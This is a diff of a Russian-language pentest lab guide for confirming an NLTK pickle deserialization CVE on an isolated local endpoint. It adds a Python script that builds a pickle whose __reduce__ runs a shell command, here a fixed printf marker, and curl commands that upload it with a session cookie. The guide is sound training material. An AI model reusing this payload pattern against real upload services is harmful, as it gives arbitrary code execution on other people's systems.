@@ -35,14 +35,71 @@ ffuf выдаёт только кандидатов. Подтвердите ка
 
 ### 3.2 Baseline и проверка версии поведения
 
-1. Загрузить маленький допустимый тестовый файл, затем маленький невалидный файл; сохранить status и сообщение ошибки.
-2. Сравнить ограничения расширения, MIME, размера и содержимого. Не загружать модели из интернета или неизвестные pickle.
-3. В Kali создайте локальный benign marker payload inline-командой Python из Приложения A.1; отдельный checkout проекта и перенос генератора на Kali не требуются.
-4. Перед отправкой проверьте `__reduce__`: payload содержит только фиксированную команду `printf`, создающую marker-файл `/tmp/nltk-cve-78683-lab-proof.txt`. Обработчик читает и удаляет этот файл. Payload не читает другие файлы, секреты и не открывает сеть. После генерации выполните `sha256sum lab-model.pkl` и `file lab-model.pkl`.
+1. Подготовить маленький невалидный pickle для negative control. Команда создаёт только файл из сериализованного пустого словаря:
+
+   \`\`\`bash
+   python3 - <<'PY'
+   import pickle
+   from pathlib import Path
+   Path("lab-model-invalid.pkl").write_bytes(pickle.dumps({}))
+   PY
+   file lab-model-invalid.pkl
+   sha256sum lab-model-invalid.pkl
+   \`\`\`
+
+2. Отправить negative-control файл только на обнаруженный изолированный маршрут LAB. Он должен завершиться контролируемой ошибкой, не traceback:
+
+   \`\`\`bash
+   curl -sS -D lab06-invalid.headers -o lab06-invalid.json -b reader.cookies -F 'model=@lab-model-invalid.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
+   head -n 1 lab06-invalid.headers
+   cat lab06-invalid.json
+   \`\`\`
+
+   Этот маршрут является специальным upstream fixture. Не отправляйте pickle на штатные audio upload endpoints.
+
+3. Создать локальный benign marker payload inline-командой Python в Kali. Отдельный checkout проекта и перенос генератора на Kali не требуются. Payload использует только фиксированный printf, создающий один marker-файл в /tmp:
+
+   \`\`\`bash
+   python3 - <<'PY'
+   import pickle
+   import subprocess
+   from pathlib import Path
+
+   class MarkerPayload:
+       def __reduce__(self):
+           command = "printf NLTK-CVE-78683-OK > /tmp/nltk-cve-78683-lab-proof.txt"
+           return (subprocess.check_output, (["/bin/sh", "-c", command],))
+
+   Path("lab-model.pkl").write_bytes(pickle.dumps(MarkerPayload()))
+   PY
+   \`\`\`
+
+4. Перед отправкой проверить __reduce__ и содержимое артефакта. Payload должен содержать только указанную фиксированную команду printf; он не читает файлы, секреты и environment, не открывает сеть и не создаёт persistence:
+
+   \`\`\`bash
+   python3 -m pickletools lab-model.pkl | sed -n '1,100p'
+   sha256sum lab-model.pkl
+   file lab-model.pkl
+   \`\`\`
+
+   Обработчик читает и удаляет marker-файл после обработки. Не заменяйте команду на другие операции и не используйте сторонние pickle.
 
 ### 3.3 Безопасное подтверждение CVE
 
-Для подтверждения именно upstream CVE используйте отдельный изолированный маршрут LAB `POST /_lab/cve/nltk-model/`, указанный в начале руководства как контрольная точка Whitebox. Это специальный PoC endpoint, а не утверждение о том, что штатная загрузка Playlist Bridge обрабатывает NLTK-модели. В Blackbox сначала обнаружьте маршрут через доступную навигацию, HTML/JS, OpenAPI или ограниченный discovery; если маршрут не обнаружен, зафиксируйте это ограничение и не подменяйте его предположением. Затем отправьте benign payload командой `curl -F` из Приложения A; Burp Repeater — необязательная альтернатива. Положительное доказательство — ответ содержит `deserialization_path=TransitionParser.parse` и ожидаемый marker; это подтверждает достижение upstream vulnerable method на изолированном endpoint, но само по себе не доказывает уязвимость штатного бизнес-workflow. Сохранить обезличенные request/response, точную версию NLTK и SHA-256 payload. Не используйте сторонние pickle и не расширяйте PoC.
+Для подтверждения именно upstream CVE используйте отдельный изолированный маршрут LAB POST /_lab/cve/nltk-model/. Это специальный PoC endpoint, а не утверждение о том, что штатная загрузка Playlist Bridge обрабатывает NLTK-модели. В Blackbox сначала обнаружьте маршрут через доступную навигацию, HTML/JS, OpenAPI или ограниченный discovery; если маршрут не обнаружен, зафиксируйте это ограничение и не подменяйте его предположением.
+
+1. Отправить созданный benign payload с reader session:
+
+   \`\`\`bash
+   curl -sS -D lab06-nltk.headers -o lab06-nltk.json -b reader.cookies -F 'model=@lab-model.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
+   head -n 1 lab06-nltk.headers
+   cat lab06-nltk.json
+   sha256sum lab06-nltk.headers lab06-nltk.json lab-model.pkl
+   \`\`\`
+
+2. Положительное доказательство — ответ содержит deserialization_path=TransitionParser.parse и proof=NLTK-CVE-78683-OK; это подтверждает достижение upstream vulnerable method на изолированном endpoint. Само по себе оно не доказывает уязвимость штатного бизнес-workflow. Если marker отсутствует или получен HTTP 400, зафиксируйте фактический результат как неподтверждённый.
+
+3. Сохранить обезличенные request/response, точную версию NLTK и SHA-256 payload. Не используйте сторонние pickle и не расширяйте PoC.
 
 ### Командный сценарий: разведка загрузочного workflow
 
